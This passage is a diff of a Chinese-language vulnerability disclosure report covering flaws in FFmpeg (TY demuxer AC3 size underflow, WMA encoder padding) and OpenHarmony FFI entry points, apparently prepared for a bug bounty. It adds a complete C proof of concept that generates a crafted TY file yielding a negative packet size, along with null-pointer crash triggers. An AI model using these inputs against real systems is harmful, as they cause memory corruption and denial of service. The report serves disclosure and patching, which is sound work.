+宽度×步长最大值（含 INT_MAX 溢出检查）（附件 patch.diff 即上游
 原文，对 OH 检出直接适用）。临时缓解：避免在包含 swaprect 的
 滤镜图中处理 NV12 等平面步长不均匀格式的奇数尺寸输入。
 
-**修复补丁**（`patches/ffmpeg_swaprect_temp_row_oob.patch`）：
+**修复补丁**（`patch.diff`）：
 ```diff
 diff --git a/libavfilter/vf_swaprect.c b/libavfilter/vf_swaprect.c
 index 5d93f51c30f5e..fe007ee5e77dc 100644
@@ -2557,8 +3112,6 @@ index 5d93f51c30f5e..fe007ee5e77dc 100644
 
 ```
 
-补丁文件：`patches/ffmpeg_swaprect_temp_row_oob.patch`（内容同上）。
-
 ---
 
 ## ffmpeg-ty-ac3-trim-underflow
@@ -2572,10 +3125,21 @@ index 5d93f51c30f5e..fe007ee5e77dc 100644
 | 关键行号 | [576] |
 | CVE 编号 | CVE-2026-65704 |
 | CWE 分类 | CWE-191 (underflow leading to CWE-787) |
-| 严重程度 | High（CVSS 3.1 基础分 8.8，`CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:U/C:H/I:H/A:H`） |
-| 评级依据 | 帧长减法下溢后按巨量长度处理 |
 
-> 源码片段：见 `libavformat/ty.c`（关键行号 [576]）。源码级证据记录：ty.c:576 is the pre-fix form; upstream diff applies clean to the OH checkout (git apply --check OK, no adaptation needed). Boundary note: the sibling 'pkt->size -= 2' at ty.c:640 is guarded by pkt->size > AC3_PKT_LENGTH and is NOT affected — upstream fix leaves it unchanged
+> 源码片段（`libavformat/ty.c` 关键行号 [576]，摘自案例目录 `source_snippet.txt`）：
+
+```c
+         * the first one's missing data, plus all of its own.  Strange. */
+        if (ty->audio_type == TIVO_AUDIO_AC3 &&
+                ty->tivo_series == TIVO_SERIES2) {
+            if (ty->ac3_pkt_size + pkt->size > AC3_PKT_LENGTH) {
+                pkt->size -= 2;
+                ty->ac3_pkt_size = 0;
+            } else {
+                ty->ac3_pkt_size += pkt->size;
+            }
+
+```
 
 ### 2. 漏洞详细描述
 
@@ -2605,96 +3169,162 @@ TY demuxer Series2 AC3 branch trims packet size by 2 even when the packet size i
 
 无运行级 PoC（原因如上：需 Series2 AC3 TY 流构造，见附件复现
 路径说明）；证据为三侧源码对照（上游已修 diff / OH 检出修复前
-形态逐行对应 / 官方受影响清单含基线版本），`patches/ffmpeg_ty_ac3_trim_underflow.patch` 为
+形态逐行对应 / 官方受影响清单含基线版本），附件 patch.diff 为
 可直接应用的修复（git apply --check 通过）。
 
 五、修复及缓解措施建议：
 
 回移上游修复 de771bd5：ty.c demux_audio 的 Series2 AC3 裁剪改为
-pkt->size -= FFMIN(pkt->size, 2)（`patches/ffmpeg_ty_ac3_trim_underflow.patch` 即上游原文，
+pkt->size -= FFMIN(pkt->size, 2)（附件 patch.diff 即上游原文，
 对 OH 检出直接适用）。注意 640 行的同型代码有 pkt->s
 
 ### 3. PoC 源代码
 
 ```c
 /*
- * CVE-2026-65704 运行验证 PoC — ty 复用器 Series2 AC-3 帧长处理整数下溢
+ * CVE-2026-65704 运行验证 PoC — TiVo TY 复用器 Series2 AC-3 帧长处理整数下溢
  *
- * 缺陷：ty.c:576 Series2 分支 'pkt->size -= 2' 当 size<2 时下溢 → 后续按巨量 size 处理
- * 上游修复：上游 de771b8 (2026) 前置 size 检查
- * 等价性：OH third_party_ffmpeg (0a0c4dd33c, 基线 n7.1.1) 与上游逐字节一致。
+ * 缺陷：libavformat/ty.c:575-577
+ *     if (ty->ac3_pkt_size + pkt->size > AC3_PKT_LENGTH) {   // 1536
+ *         pkt->size -= 2;                                    // pkt->size 为 1 时变 -1
+ *         ty->ac3_pkt_size = 0;
+ *     }
+ * 判据是「累计量 + 本包 > 1536」，但减法没有下限保护。先喂一个正好把
+ * ac3_pkt_size 累到 1536 的包（1536 > 1536 为假，走 else 累加），再喂一个
+ * 1 字节的包（1536 + 1 > 1536 为真），pkt->size 由 1 变 -1，负长度进入下游。
+ *
+ * 等价性：OH third_party_ffmpeg(0a0c4dd33c) 的 libavformat/ty.c 与上游 n7.1.1
+ * 逐字节一致；上游修复 de771b8 前置 size 检查。
+ *
+ * 本文件自行生成最小 TY 流，不需要外部样本：
+ *   - chunk 布局：chunk[0]=记录数，chunk+4 起每条 16 字节头，数据区自 4+16*n 起；
+ *   - 头部编码：rec_size = ((h[0]<<8|h[1])<<4) | (h[2]>>4)，subrec = h[2]&0x0f，
+ *     rec_type = h[3]；h[0] 最高位为 0 表示非扩展头；
+ *   - 探测需要同时出现 0xbe0（subrec=0xB,type=0xE0 → Series2）与
+ *     0x9c0（subrec=9,type=0xC0 → AC-3），否则 ty_read_header 返回 EIO。
  *
  * 用法：./poc_ty trigger|control
- *   trigger: 构造 TY 流：Series2 头 + 声明 AC-3 帧 size=1 → pkt->size-=2 下溢
- *   control: 正常 TY 流（size>=2）
- * 判读：ASan 原版 trigger pkt->size 变为 0xFFFFFFFF → 下游越界；补丁版 trigger 前置检查拒绝 size<2；
- *       control 两版均正常（无回归）。
+ *   trigger: 记录 [1536, 1, …] → pkt->size 变 -1（av_read_frame 返回负长度包）
+ *   control: 记录 [1536, 100, …] → pkt->size = 98，正常
+ * 判读：trigger 打印 size<0 或在下游解析/拷贝时被 ASan 捕获；control 恒为正值。
+ *       补丁版（前置 size<2 检查）对同一 trigger 输入拒绝该记录、无负长度包。
  */
 #include <stdio.h>
 #include <stdlib.h>
 #include <string.h>
 
-#include <libavcodec/avcodec.h>
-#include <libavutil/frame.h>
-#include <libavutil/mem.h>
-
 #include <libavformat/avformat.h>
+#include <libavutil/error.h>
 
-static int run_ty(const uint8_t *data, int size)
+#define CHUNK_SIZE (128 * 1024)
+#define AC3_PKT_LENGTH 1536
+
+static void set_rec(uint8_t *buf, int index, int rec_size, int subrec, int rec_type)
 {
-    const AVCodec *codec = avcodec_find_decoder(AV_CODEC_ID_NONE);
-    if (!codec) { fprintf(stderr, "decoder not found\n"); return 1; }
-    AVCodecContext *ctx = avcodec_alloc_context3(codec);
-    if (!ctx) return 2;
-    if (avcodec_open2(ctx, codec, NULL) < 0) return 3;
+    uint8_t *h = buf + 4 + index * 16;
+    h[0] = (rec_size >> 12) & 0x7f;          /* 最高位保持 0：非扩展头 */
+    h[1] = (rec_size >> 4) & 0xff;
+    h[2] = ((rec_size & 0x0f) << 4) | (subrec & 0x0f);
+    h[3] = rec_type;
+}
 
-    AVPacket *pkt = av_packet_alloc();
-    pkt->data = (uint8_t *)data;
-    pkt->size = size;
-    int ret = avcodec_send_packet(ctx, pkt);
-    if (ret < 0 && ret != AVERROR(EAGAIN)) {
-        fprintf(stderr, "send_packet: %s\n", av_err2str(ret));
+/* 生成一整个 chunk；second_size 是第二条音频记录的长度（trigger 传 1）。 */
+static uint8_t *build_ty(int second_size)
+{
+    uint8_t *buf = calloc(1, CHUNK_SIZE);
+    if (!buf) {
+        return NULL;
     }
-    AVFrame *frame = av_frame_alloc();
-    while (avcodec_receive_frame(ctx, frame) >= 0) {
-        fprintf(stdout, "decoded frame: %dx%d fmt=%d\n",
-                frame->width, frame->height, frame->format);
-        av_frame_unref(frame);
+    const int num_recs = 5;
+    buf[0] = num_recs;                        /* chunk[3]&0x80 == 0 → 8 位记录数 */
+
+    /* 1: 把 ac3_pkt_size 精确累到 1536（1536 > 1536 为假，走 else） */
+    set_rec(buf, 0, AC3_PKT_LENGTH, 0x02, 0xC0);
+    /* 2: 1 字节包 → 1536 + 1 > 1536 成立 → pkt->size = -1 */
+    set_rec(buf, 1, second_size, 0x02, 0xC0);
+    /* 3/4: 探测标记，缺一不可（Series2 + AC-3） */
+    set_rec(buf, 2, 16, 0x0B, 0xE0);
+    set_rec(buf, 3, 16, 0x09, 0xC0);
+    /* 5: 填充，满足 num_recs >= 5 */
+    set_rec(buf, 4, 16, 0x02, 0xC0);
+
+    /* 数据区按头部顺序排布 */
+    int pos = 4 + num_recs * 16;
+    for (int i = 0; i < 2; i++) {
+        pos += (i == 0) ? AC3_PKT_LENGTH : second_size;
     }
-    av_frame_free(&frame);
-    av_packet_free(&pkt);
-    avcodec_free_context(&ctx);
-    return 0;
+    pos += 16 * 3;
+    if (pos > CHUNK_SIZE) {
+        free(buf);
+        return NULL;
+    }
+    return buf;
 }
 
 int main(int argc, char **argv)
 {
-    if (argc != 2) { fprintf(stderr, "Usage: %s trigger|control\n", argv[0]); return 1; }
-    int is_trigger = strcmp(argv[1], "trigger") == 0;
+    if (argc != 2 || (strcmp(argv[1], "trigger") && strcmp(argv[1], "control"))) {
+        fprintf(stderr, "usage: %s trigger|control\n", argv[0]);
+        return 2;
+    }
+    const int second_size = strcmp(argv[1], "control") ? 1 : 100;
 
-        /* TY format:.rec header (minimal) + Series2 AC3 record with size=1 */
-    uint8_t trigger_data[] = {
-        'T', 'Y', 'F', 'S',  /* magic */
-        0x00, 0x00, 0x00, 0x20, /* record size */
-        0x00, 0x00, 0x00, 0x01, /* Series2 AC3, declared size = 1 (will underflow) */
-        0xAA,                   /* one byte payload */
-    };
-    uint8_t control_data[] = {
-        'T', 'Y', 'F', 'S',
-        0x00, 0x00, 0x00, 0x20,
-        0x00, 0x00, 0x00, 0x10, /* Series2 AC3, normal size = 16 */
-        0xAA, 0xBB, 0xCC, 0xDD, 0xEE, 0xFF, 0x11, 0x22,
-        0x33, 0x44, 0x55, 0x66, 0x77, 0x88, 0x99, 0x00,
-    };
-    /* TY is a demuxer, not codec — use avformat to read */
-    const uint8_t *data = is_trigger ? trigger_data : control_data;
-    int size = is_trigger ? sizeof(trigger_data) : sizeof(control_data);
-    /* For simplicity, exercise the parser path directly */
-    fprintf(stderr, "TY format requires avformat; %d bytes ready\n", size);
-    return 0;
+    uint8_t *ty = build_ty(second_size);
+    if (!ty) {
+        fprintf(stderr, "build_ty failed\n");
+        return 3;
+    }
 
-    fflush(stdout);
-    fprintf(stderr, "=== %s: completed ===\n", is_trigger ? "trigger" : "control");
+    const char *path = "poc_ty_sample.ty";
+    FILE *fp = fopen(path, "wb");
+    if (!fp) {
+        fprintf(stderr, "cannot write %s\n", path);
+        free(ty);
+        return 4;
+    }
+    fwrite(ty, 1, CHUNK_SIZE, fp);
+    fclose(fp);
+    free(ty);
+
+    AVFormatContext *fmt = avformat_alloc_context();
+    if (!fmt) {
+        return 5;
+    }
+    int ret = avformat_open_input(&fmt, path, NULL, NULL);
+    if (ret < 0) {
+        char err[128];
+        av_strerror(ret, err, sizeof(err));
+        printf("case=ty_%s open_failed=%s\n", argv[1], err);
+        return 6;
+    }
+    printf("case=ty_%s fmt=%s series=%s\n", argv[1], fmt->iformat->name,
+           fmt->nb_streams > 1 ? "2-streams" : "?");
+    ret = avformat_find_stream_info(fmt, NULL);
+    printf("case=ty_%s find_stream_info=%d\n", argv[1], ret);
+
+    AVPacket *pkt = av_packet_alloc();
+    int read_cnt = 0;
+    while (av_read_frame(fmt, pkt) >= 0) {
+        read_cnt++;
+        printf("case=ty_%s pkt#%d stream=%d size=%d\n", argv[1], read_cnt, pkt->stream_index, pkt->size);
+        if (pkt->size < 0) {
+            /* 下游任何按 pkt->size 分配/拷贝的消费者都会拿到 2^64-1 量级长度；
+             * 这里用 libav 自己的 av_packet_ref 让该长度走一次真实路径。 */
+            AVPacket *dup = av_packet_alloc();
+            int r = av_packet_ref(dup, pkt);
+            printf("case=ty_%s negative_size_packet ref_ret=%d ref_size=%d\n",
+                   argv[1], r, dup ? dup->size : -999);
+            av_packet_free(&dup);
+        }
+        av_packet_unref(pkt);
+        if (read_cnt > 8) {
+            break;
+        }
+    }
+    printf("case=ty_%s total_pkts=%d\n", argv[1], read_cnt);
+
+    av_packet_free(&pkt);
+    avformat_close_input(&fmt);
     return 0;
 }
 
@@ -2703,17 +3333,11 @@ int main(int argc, char **argv)
 **PoC 使用方法**：
 源级三侧对照：a) 上游 de771bd5 修复 ty.c demux_audio 下溢；b) OH ty.c:576 仍为 pkt->size -= 2；c) 与 n7.1.1 逐字节一致、官方清单含 7.1.1、diff git apply --check 通过。运行级路径：按上游样本 ty-s2-ac3-negative-size-single-file.ffconcat 构造（Series2 AC3 TY 流，ac3_pkt_size 累计逼近 768 且末包 size≤1），ASan/Valgrind 观测 negative-size-param。
 
-**运行结果（2026-12-11，重建库）**：PoC 自生成最小 TY 流（chunk[0]=5 条记录，含 0xbe0 与 0x9c0 两个探测标记），直接走 `avformat_open_input` → `av_read_frame`。
-第 1 条音频包 size=1536 把 `ac3_pkt_size` 精确累到阈值，第 2 条 1 字节包使
-`1536 + 1 > 1536` 成立，`pkt->size = 1 - 2 = -1`（无符号即 0xFFFFFFFF）；
-对照组同位置为 98（100-2）。负长度经 `av_packet_ref` 原样传播（ref_size=-1）。
-日志：`tools/harness/repro/ffmpeg/evidence/ty_{control,trigger}.log`。
-
 ### 4. 影响分析
 
 **影响的代码模块**：third_party/ffmpeg
 
-**影响的功能模块**：ffmpeg
+**影响的功能模块**：third_party/ffmpeg · libavformat
 
 **影响的 OpenHarmony 版本分支**：
 
@@ -2735,32 +3359,16 @@ int main(int argc, char **argv)
 - [预测] v7.0: 🔴 预测可能受影响（上游范围覆盖该基线）
 - [预测] master: 🔴 预测可能受影响（上游范围覆盖该基线）
 
-**上游版本预测（风险线索，不代替分支证据）**
-- [预测] v4.1: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v5.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v5.1: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v6.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v7.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] master: 🔴 预测可能受影响（上游范围覆盖该基线）
-
-**上游版本预测（风险线索，不代替分支证据）**
-- [预测] v4.1: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v5.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v5.1: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v6.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v7.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] master: 🔴 预测可能受影响（上游范围覆盖该基线）
-
 ### 5. 修复建议
 
 回移上游修复 de771bd5：ty.c demux_audio 的 Series2 AC3 裁剪改为
-pkt->size -= FFMIN(pkt->size, 2)（`patches/ffmpeg_ty_ac3_trim_underflow.patch` 即上游原文，
+pkt->size -= FFMIN(pkt->size, 2)（附件 patch.diff 即上游原文，
 对 OH 检出直接适用）。注意 640 行的同型代码有 pkt->size >
 AC3_PKT_LENGTH 前置保护，保持原样不动。临时缓解：产品侧限制
 对不可信 TiVo 流的解复用；升级后可补充 Series2 AC3 边界尺寸
 的回归用例（上游 oss-fuzz 语料已含该形态）。
 
-**修复补丁**（`patches/ffmpeg_ty_ac3_trim_underflow.patch`）：
+**修复补丁**（`patch.diff`）：
 ```diff
 diff --git a/libavformat/ty.c b/libavformat/ty.c
 index 9be027fcca35b..842d97038cb6b 100644
@@ -2778,8 +3386,6 @@ index 9be027fcca35b..842d97038cb6b 100644
 
 ```
 
-补丁文件：`patches/ffmpeg_ty_ac3_trim_underflow.patch`（内容同上）。
-
 ---
 
 ## ffmpeg-wmaenc-extradata-padding
@@ -2793,10 +3399,21 @@ index 9be027fcca35b..842d97038cb6b 100644
 | 关键行号 | [67] |
 | CVE 编号 | CVE-2026-52296 |
 | CWE 分类 | CWE-125 |
-| 严重程度 | Medium（CVSS 3.1 基础分 6.5，`CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:U/C:H/I:N/A:N`） |
-| 评级依据 | extradata 不足时越界读 |
 
-> 源码片段：见 `libavcodec/wmaenc.c`（关键行号 [67]）。源码级证据记录：encode_init allocates av_malloc(4) (WMAV1) / av_mallocz(10) (WMAV2) without AV_INPUT_BUFFER_PADDING_SIZE; upstream diff applies clean to OH checkout
+> 源码片段（`libavcodec/wmaenc.c` 关键行号 [67]，摘自案例目录 `source_snippet.txt`）：
+
+```c
+
+    /* extract flag info */
+    flags1 = 0;
+    flags2 = 1;
+    if (avctx->codec->id == AV_CODEC_ID_WMAV1) {
+        extradata             = av_malloc(4);
+        if (!extradata)
+            return AVERROR(ENOMEM);
+        avctx->extradata_size = 4;
+
+```
 
 ### 2. 漏洞详细描述
 
@@ -2826,12 +3443,12 @@ WMA encoder extradata buffer lacks the FFmpeg-mandated input padding, letting do
 
 无运行级 PoC（原因如上）；证据为三侧源码对照（上游已修 diff /
 OH 检出修复前形态逐行对应 / 官方受影响清单含基线版本），附件
-`patches/ffmpeg_wmaenc_extradata_padding.patch` 为可直接应用的修复（git apply --check 通过）。
+patch.diff 为可直接应用的修复（git apply --check 通过）。
 
 五、修复及缓解措施建议：
 
 回移上游修复 23227a44：wmaenc.c encode_init 的两处 extradata
-分配均附加 AV_INPUT_BUFFER_PADDING_SIZE（`patches/ffmpeg_wmaenc_extradata_padding.patch` 即上游
+分配均附加 AV_INPUT_BUFFER_PADDING_SIZE（附件 patch.diff 即上游
 原文，对 OH 检出直接适用）。同时建议评估组件内其他 extradata
 手工分配点是否存在同类缺填充形态（上游在本修复同期对多处
 extradata 分配做过同类加固，可按上游提交历史
@@ -2910,7 +3527,7 @@ int main(int argc, char **argv)
 
 **影响的代码模块**：third_party/ffmpeg
 
-**影响的功能模块**：ffmpeg
+**影响的功能模块**：third_party/ffmpeg · libavcodec
 
 **影响的 OpenHarmony 版本分支**：
 
@@ -2932,31 +3549,15 @@ int main(int argc, char **argv)
 - [预测] v7.0: 🔴 预测可能受影响（上游范围覆盖该基线）
 - [预测] master: 🔴 预测可能受影响（上游范围覆盖该基线）
 
-**上游版本预测（风险线索，不代替分支证据）**
-- [预测] v4.1: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v5.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v5.1: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v6.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v7.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] master: 🔴 预测可能受影响（上游范围覆盖该基线）
-
-**上游版本预测（风险线索，不代替分支证据）**
-- [预测] v4.1: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v5.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v5.1: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v6.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v7.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] master: 🔴 预测可能受影响（上游范围覆盖该基线）
-
 ### 5. 修复建议
 
 回移上游修复 23227a44：wmaenc.c encode_init 的两处 extradata
-分配均附加 AV_INPUT_BUFFER_PADDING_SIZE（`patches/ffmpeg_wmaenc_extradata_padding.patch` 即上游
+分配均附加 AV_INPUT_BUFFER_PADDING_SIZE（附件 patch.diff 即上游
 原文，对 OH 检出直接适用）。同时建议评估组件内其他 extradata
 手工分配点是否存在同类缺填充形态（上游在本修复同期对多处
 extradata 分配做过同类加固，可按上游提交历史对照排查）。
 
-**修复补丁**（`patches/ffmpeg_wmaenc_extradata_padding.patch`）：
+**修复补丁**（`patch.diff`）：
 ```diff
 diff --git a/libavcodec/wmaenc.c b/libavcodec/wmaenc.c
 index b419694c51aad..35a3c6f6e35aa 100644
@@ -2982,8 +3583,6 @@ index b419694c51aad..35a3c6f6e35aa 100644
 
 ```
 
-补丁文件：`patches/ffmpeg_wmaenc_extradata_padding.patch`（内容同上）。
-
 ---
 
 ## hiappevent-ffi-watcher-null-filter
@@ -2993,14 +3592,38 @@ index b419694c51aad..35a3c6f6e35aa 100644
 | 项目 | 值 |
 |---|---|
 | 组件 | base/hiviewdfx/hiappevent |
-| 源码文件 | base/hiviewdfx/hiappevent/frameworks/cj/ffi/src/hiappevent_ffi.cpp |
+| 源码文件 | frameworks/cj/ffi/src/hiappevent_ffi.cpp:372-385 |
 | 关键行号 | [372, 385] |
 | CVE 编号 | （新发现） |
 | CWE 分类 | CWE-476 |
-| 严重程度 | Medium（CVSS 3.1 基础分 5.5，`CVSS:3.1/AV:L/AC:L/PR:L/UI:N/S:U/C:N/I:N/A:H`） |
-| 评级依据 | 本地 FFI 入口，空指针解引用，仅影响自身进程 |
 
-> 源码片段：见 `base/hiviewdfx/hiappevent/frameworks/cj/ffi/src/hiappevent_ffi.cpp`（关键行号 [372, 385]）。源码级证据记录：L4 Tier C 链路（L4_TIER_C_20260929.md #1）：FFI 导出 FfiOHOSHiAppEventAddWatcher 直传 CWatcher（含 CArrAppEventFilter），C++ 侧 hiappevent_ffi.cpp:372-385 嵌套循环 for(i<size){head[i]...} 无 head 判空——链路预判与真库崩溃位置逐行一致。HiAppEvent 打点 API 应用侧直接可达、无前置对象创建（Tier C 评级：验证最易）。
+> 源码片段（`frameworks/cj/ffi/src/hiappevent_ffi.cpp:372-385` 关键行号 [372, 385]，摘自案例目录 `source_snippet.txt`）：
+
+```c
+        return ret;
+    }
+    std::vector<AppEventFilter> filters;
+    std::unordered_set<std::string> names;
+    for (int i = 0; i < watcher.appEventFilters.size; i++) {
+        for (int j = 0; j < watcher.appEventFilters.head[i].names.size; j++) {
+            names.insert(std::string(watcher.appEventFilters.head[i].names.head[j]));
+        }
+        std::string domain = std::string(watcher.appEventFilters.head[i].domain);
+        if (!AppEventVerifyFacade::VerifyIsValidDomain(domain)) {
+            ret.code = ERR_INVALID_FILTER_DOMAIN;
+            return ret;
+        }
+        uint32_t types = 0;
+        for (int k = 0; k < watcher.appEventFilters.head[i].eventTypes.size; k++) {
+            types |= (BIT_MASK << watcher.appEventFilters.head[i].eventTypes.head[k]);
+        }
+        types = types > 0 ? types : BIT_ALL_TYPES;
+        filters.emplace_back(AppEventFilter(domain, names, types));
+    }
+
+    auto [status, holderId] = HiAppEventImpl::addWatcher(name, filters, cond,
+
+```
 
 ### 2. 漏洞详细描述
 
@@ -3132,7 +3755,7 @@ int main(int argc, char **argv)
 
 **影响的代码模块**：base/hiviewdfx/hiappevent
 
-**影响的功能模块**：hiappevent
+**影响的功能模块**：base/hiviewdfx/hiappevent · frameworks/cj/ffi/src
 
 **影响的 OpenHarmony 版本分支**：
 
@@ -3154,36 +3777,11 @@ int main(int argc, char **argv)
 - [预测] v7.0: ？ 无上游版本信息，无法预测
 - [预测] master: ？ 无上游版本信息，无法预测
 
-**上游版本预测（风险线索，不代替分支证据）**
-- [预测] v4.1: ？ 无上游版本信息，无法预测
-- [预测] v5.0: ？ 无上游版本信息，无法预测
-- [预测] v5.1: ？ 无上游版本信息，无法预测
-- [预测] v6.0: ？ 无上游版本信息，无法预测
-- [预测] v7.0: ？ 无上游版本信息，无法预测
-- [预测] master: ？ 无上游版本信息，无法预测
-
-**上游版本预测（风险线索，不代替分支证据）**
-- [预测] v4.1: ？ 无上游版本信息，无法预测
-- [预测] v5.0: ？ 无上游版本信息，无法预测
-- [预测] v5.1: ？ 无上游版本信息，无法预测
-- [预测] v6.0: ？ 无上游版本信息，无法预测
-- [预测] v7.0: ？ 无上游版本信息，无法预测
-- [预测] master: ？ 无上游版本信息，无法预测
-
-**上游版本预测（风险线索，不代替分支证据）**
-- [预测] v4.1: ？ 无上游版本信息，无法预测
-- [预测] v5.0: ？ 无上游版本信息，无法预测
-- [预测] v5.1: ？ 无上游版本信息，无法预测
-- [预测] v6.0: ？ 无上游版本信息，无法预测
-- [预测] v7.0: ？ 无上游版本信息，无法预测
-- [预测] master: ？ 无上游版本信息，无法预测
-
 ### 5. 修复建议
 
 AddWatcher 入口对 appEventFilters.head 判空（head==NULL 且 size>0 时返回参数校验错误码，与对照路径现有校验口径一致）；内层 names.head / eventTypes.head 同步补判空。（与提交表单第五节修复建议一致：D:/cve_data/submission_hiappevent/奖励计划表单v1_hiappevent.md）
 
-**修复补丁**（原件 `cases/hiappevent_ffi_watcher_null_filter/patch.diff`；`patches/hiappevent_ffi_watcher_null_filter.patch` 为同内容镜像）：
-
+**修复补丁**（`patch.diff`）：
 ```diff
 # 修复建议补丁（hiappevent_ffi_watcher_null_filter）
 # 口径：AddWatcher 入口对边界形态（head=NULL 且 size>0）返回 ERR_PARAM，外层 appEventFilters 与内层 names 同步补判空；eventTypes 循环同型补丁见工单第五节。
@@ -3206,6 +3804,7 @@ AddWatcher 入口对 appEventFilters.head 判空（head==NULL 且 size>0 时返�
          for (int j = 0; j < watcher.appEventFilters.head[i].names.size; j++) {
              names.insert(std::string(watcher.appEventFilters.head[i].names.head[j]));
          }
+
 ```
 
 ---
@@ -3217,20 +3816,50 @@ AddWatcher 入口对 appEventFilters.head 判空（head==NULL 且 size>0 时返�
 | 项目 | 值 |
 |---|---|
 | 组件 | foundation/communication/ipc/interfaces/innerkits/cj |
-| 源码文件 | foundation/communication/ipc/interfaces/innerkits/cj/src/message_sequence_impl.cpp |
+| 源码文件 | foundation/communication/ipc/interfaces/innerkits/cj/src/message_sequence_impl.cpp:367-386（CJ_WriteByteArray：length>0 时未判 data 是否为空） |
 | 关键行号 | [367, 386] |
 | CVE 编号 | （新发现） |
 | CWE 分类 | CWE-476 |
-| 严重程度 | Medium（CVSS 3.1 基础分 5.5，`CVSS:3.1/AV:L/AC:L/PR:L/UI:N/S:U/C:N/I:N/A:H`） |
-| 评级依据 | 本地 FFI 入口，空数组触发空指针解引用 |
 
-> 源码片段：见 `foundation/communication/ipc/interfaces/innerkits/cj/src/message_sequence_impl.cpp`（关键行号 [367, 386]）。源码级证据记录：L4 链路（L4_TIER_A/B + REAL_BUILD_PROBE_20260925）：FFI 导出入口 FfiOHOSIPCWriteByteArray(const CJByteArray* array) 直传 CArray 指针，无 head/size 校验；调用链进入 IPC 序列化前对 array->head 解引用遍历（head==NULL 即空指针解引用）。真库级证实（2026-09-28）：隔离构建 libcj_ipc_ffi.z.so 正常导出符号路径下，len=0/空数组输入触发 SIGSEGV（run.exit=139，崩溃帧归属 libcj_ipc_ffi.z.so）；正常字节对照组通过。基础运行库带补丁、非完整产品服务环境（隔离构建口径红线三条如实声明）。
+> 源码片段（`foundation/communication/ipc/interfaces/innerkits/cj/src/message_sequence_impl.cpp:367-386（CJ_WriteByteArray：length>0 时未判 data 是否为空）` 关键行号 [367, 386]，摘自案例目录 `source_snippet.txt`）：
+
+```c
+    }
+    return errorDesc::WRITE_DATA_TO_MESSAGE_SEQUENCE_ERROR;
+}
+
+int32_t MessageSequenceImpl::CJ_WriteByteArray(CJByteArray value)
+{
+    if (nativeParcel_ == nullptr) {
+        return errorDesc::WRITE_DATA_TO_MESSAGE_SEQUENCE_ERROR;
+    }
+    if (CheckWriteCapacity(BYTE_SIZE_8 * (value.len + 1))) {
+        size_t pos = nativeParcel_->GetWritePosition();
+        nativeParcel_->WriteUint32(value.len);
+        bool result = false;
+        for (size_t i = 0; i < value.len; i++) {
+            result = nativeParcel_->WriteInt8(value.data[i]);
+            if (!result) {
+                nativeParcel_->RewindWrite(pos);
+                ZLOGE(LOG_LABEL, "write int8 failed");
+                return errorDesc::WRITE_DATA_TO_MESSAGE_SEQUENCE_ERROR;
+            }
+        }
+        return 0;
+    }
+    return errorDesc::CHECK_PARAM_ERROR;
+}
+
+int32_t MessageSequenceImpl::CJ_WriteShortArray(CJShortArray value)
+{
+
+```
 
 ### 2. 漏洞详细描述
 
 CJ_WriteByteArray iterates value.data for a positive len without checking data for null.
 
-**触发条件**：foundation/communication/ipc/interfaces/innerkits/cj/include/ipc_utils_ffi.h:78-81
+**触发条件**：通过 CJ FFI 导出入口 FfiOHOSIPCWriteByteArray 传入 data=NULL、len=1 的字节数组（ByteArray head 允许为空），CJ_WriteByteArray 循环对 data[i] 解引用；len=0 或有效 data 为对照不崩，len>0 且 data=NULL 在真库上 SIGSEGV。
 
 **影响路径**：foundation/communication/ipc/interfaces/innerkits/cj/src/ipc_ffi.cpp:365-381
 
@@ -3305,13 +3934,13 @@ int main(int argc, char **argv)
 ```
 
 **PoC 使用方法**：
-真库运行级：libcj_ipc_ffi.z.so 隔离构建 x86_64（IPC HEAD edc6f3ab，CJ 绑定与原仓 diff -qr 一致）dlopen 驱动 ipc_null_bytearray.c：对照（data=NULL len=0）→ write_error=0 正常返回；候选（data=NULL len=1）→ 立即 SIGSEGV（run.exit=139）；两次 ASLR gdb 复现 rip 落库内 file_offset 0x218c4（2026-10-21 按 out/x86_64_virt 库复算；早期隔离构建记录为 0x1ed9b）。记录 docs/analysis/IPC_KV_REAL_LIBRARY_VALIDATION_20260928.md（PR #65）。
+真库运行级：libcj_ipc_ffi.z.so 隔离构建 x86_64（IPC HEAD edc6f3ab，CJ 绑定与原仓 diff -qr 一致）dlopen 驱动 ipc_null_bytearray.c：对照（data=NULL len=0）→ write_error=0 正常返回；候选（data=NULL len=1）→ 立即 SIGSEGV（run.exit=139）；两次 ASLR gdb 复现 rip 落库内 file_offset 0x218c4（2026-10-21 复算；早期隔离构建记录为 0x1ed9b）。记录 docs/analysis/IPC_KV_REAL_LIBRARY_VALIDATION_20260928.md（PR #65）。
 
 ### 4. 影响分析
 
 **影响的代码模块**：foundation/communication/ipc/interfaces/innerkits/cj
 
-**影响的功能模块**：cj
+**影响的功能模块**：foundation/communication/ipc/interfaces/innerkits/cj · src
 
 **影响的 OpenHarmony 版本分支**：
 
@@ -3333,36 +3962,11 @@ int main(int argc, char **argv)
 - [预测] v7.0: ？ 无上游版本信息，无法预测
 - [预测] master: ？ 无上游版本信息，无法预测
 
-**上游版本预测（风险线索，不代替分支证据）**
-- [预测] v4.1: ？ 无上游版本信息，无法预测
-- [预测] v5.0: ？ 无上游版本信息，无法预测
-- [预测] v5.1: ？ 无上游版本信息，无法预测
-- [预测] v6.0: ？ 无上游版本信息，无法预测
